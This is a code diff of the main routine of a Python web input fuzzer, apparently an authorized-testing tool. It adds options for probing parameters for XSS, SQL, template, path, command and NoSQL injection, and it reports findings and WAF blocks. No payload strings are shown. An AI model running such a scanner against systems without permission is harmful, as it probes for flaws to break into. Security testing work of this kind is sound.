-    parser.add_argument("--user-agent", default="InputFuzzer/1.0", help="Custom User-Agent")
-    parser.add_argument("--timeout", type=int, default=10, help="Request timeout in seconds")
-    parser.add_argument("--output-json", help="Write JSON report to file")
+    ap = argparse.ArgumentParser(description="Evidence-based web input fuzzer")
+    ap.add_argument("--url", required=True)
+    ap.add_argument("--method", default="GET", choices=["GET", "POST", "PUT", "PATCH"])
+    ap.add_argument("--param", action="append", dest="params", required=True, help="Parameter to fuzz (repeatable)")
+    ap.add_argument("--types", default="xss,sqli,ssti,path,cmdi",
+                    help="Comma list of xss,sqli,ssti,path,cmdi,nosql or 'all'")
+    ap.add_argument("--payload-type", help=argparse.SUPPRESS)        # v1 compatibility
+    ap.add_argument("--json", action="store_true", help="Send POST/PUT body as JSON")
+    ap.add_argument("--base", help="Base values: 'a=1&b=2' or JSON with --json")
+    ap.add_argument("-H", "--header", action="append", help="Extra header 'Name: value' (repeatable)")
+    ap.add_argument("--payload-file", help="Extra payloads, one per line (appended to the original value)")
+    ap.add_argument("--time-delay", type=int, default=4, help="Seconds for time-based tests (0 disables)")
+    ap.add_argument("--delay", type=float, default=0.0, help="Pause between requests (s)")
+    ap.add_argument("--max-requests", type=int, default=0)
+    ap.add_argument("--timeout", type=float, default=15)
+    ap.add_argument("--user-agent", default="InputFuzzer/2.0 (authorized-testing)")
+    ap.add_argument("--output-json")
+    a = ap.parse_args()
 
-    args = parser.parse_args()
+    types_s = a.payload_type if a.payload_type else a.types
+    all_types = ["xss", "sqli", "ssti", "path", "cmdi", "nosql"]
+    types = all_types if types_s == "all" else [t.strip() for t in types_s.split(",") if t.strip()]
+    bad = [t for t in types if t not in all_types]
+    if bad:
+        ap.error(f"Unknown type(s): {bad}")
+    if a.method == "GET" and a.json:
+        ap.error("--json requires a body method (POST/PUT/PATCH)")
+    if a.timeout <= a.time_delay:
+        a.timeout = a.time_delay + 10
+    extra = []
+    if a.payload_file:
+        with open(a.payload_file, encoding="utf-8") as f:
+            extra = [ln.rstrip("\n") for ln in f if ln.strip() and not ln.startswith("#")]
 
-    # Build payload list
-    if args.payload_type == "all":
-        categories = list(PAYLOAD_MAP.keys())
-    else:
-        categories = [args.payload_type]
+    t = Target(a)
+    fz = Fuzzer(t, types, a.time_delay, extra)
+    print(f"=== Input Fuzzer v2 === {a.method} {t.url}  types={','.join(types)}")
+    try:
+        for p in a.params:
+            fz.run(p)
+    except RuntimeError as exc:
+        print(f"  [!] {exc}")
+    except KeyboardInterrupt:
+        print("  interrupted")
 
-    # Load custom payloads if provided
-    custom_payloads: List[str] = []
-    if args.payload_file:
-        with open(args.payload_file, "r", encoding="utf-8") as f:
-            custom_payloads = [line.strip() for line in f if line.strip()]
-
-    all_findings: List[Finding] = []
-
-    for param in args.params:
-        # Capture baseline for comparison
-        bl_status, bl_size, bl_ms = capture_baseline(
-            args.url, args.method, param, args.user_agent, args.timeout
-        )
-
-        print("=== Input Fuzzer ===")
-        print(f"  Target   : {args.url}")
-        print(f"  Method   : {args.method}")
-        print(f"  Param    : {param}")
-        print(f"  Category : {args.payload_type}")
-        print(f"  Baseline : {bl_status} ({bl_size} bytes, {bl_ms}ms)")
-        print()
-
-        for cat in categories:
-            payloads = PAYLOAD_MAP[cat][:]
-            if custom_payloads:
-                payloads.extend(custom_payloads)
-
-            findings = fuzz_param(
-                args.url, args.method, param, payloads, cat,
-                args.user_agent, args.timeout, bl_status, bl_ms,
-            )
-            all_findings.extend(findings)
-
-    # Print results
-    if all_findings:
-        print("Findings:")
-        _print_findings(all_findings)
-    else:
-        print("  No issues detected.")
-
-    # Summary
-    high = sum(1 for f in all_findings if f.level == "HIGH")
-    med = sum(1 for f in all_findings if f.level == "MED")
-    low = sum(1 for f in all_findings if f.level == "LOW")
-    waf = sum(1 for f in all_findings if f.category == "waf")
-    print(f"\n  Summary: {high} high, {med} medium, {low} low ({waf} WAF blocks)")
-
-    print("\n  Notes:")
-    print("  - Findings are potential issues, not confirmed exploits.")
-    print("  - Timing anomalies depend on network conditions; verify manually.")
-    print("  - HIGH findings (SSTI eval, path traversal, cmdi echo) are strong signals.")
-
-    # JSON output
-    if args.output_json:
-        report = {
-            "target": args.url,
-            "method": args.method,
-            "params": args.params,
-            "findings": _findings_to_json(all_findings),
-        }
-        with open(args.output_json, "w", encoding="utf-8") as f:
-            json.dump(report, f, indent=2)
-        print(f"\n  Report written to {args.output_json}")
+    order = {"HIGH": 0, "MEDIUM": 1, "LOW": 2, "INFO": 3}
+    fz.findings.sort(key=lambda f: order[f.severity])
+    print(f"\n  {t.count} requests, {fz.blocked} blocked by WAF/filter, {len(fz.findings)} finding(s)\n")
+    for f in fz.findings:
+        print(f"  [{f.severity}] {f.category.upper()} in '{f.param}': {f.title}")
+        print(f"      payload : {f.payload!r}")
+        if f.evidence:
+            print(f"      evidence: {f.evidence}")
+    if fz.blocked and not fz.findings:
+        print("  Note: blocking was observed; a WAF can hide vulnerable code -- test origin directly if authorised.")
+    if a.output_json:
+        with open(a.output_json, "w", encoding="utf-8") as fh:
+            json.dump({"url": a.url, "method": a.method, "requests": t.count, "blocked": fz.blocked,
+                       "findings": [asdict(f) for f in fz.findings]}, fh, indent=2)
+    sys.exit(1 if any(f.severity == "HIGH" for f in fz.findings) else 0)
 
 
 if __name__ == "__main__":
